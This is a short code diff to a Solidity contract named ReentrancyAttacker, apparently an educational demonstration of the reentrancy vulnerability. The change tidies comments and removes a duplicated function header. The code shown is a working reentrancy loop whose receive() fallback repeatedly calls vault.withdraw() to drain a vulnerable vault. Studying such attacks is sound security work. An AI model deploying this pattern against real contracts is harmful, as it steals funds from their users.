@@ -27,10 +27,9 @@ contract ReentrancyAttacker {
         vault.withdraw(); // withdraw the ETH from the vault - this will trigger the receive() function and start the reentrancy attack
     }
 
-        //called when the vault contract sends ETH back to the attacker contract during the withdraw() call
-    // it will check if the vault still has enough balance to withdraw, and if so, it will call withdraw() again to drain the vault
+        ///called when the vault contract sends ETH back to the attacker contract during the withdraw() call
+    /// it will check if the vault still has enough balance to withdraw, and if so, it will call withdraw() again to drain the vault
     receive() external payable {
-        receive() external payable {
         if (address(vault).balance >= depositAmount) {
             vault.withdraw();
         }
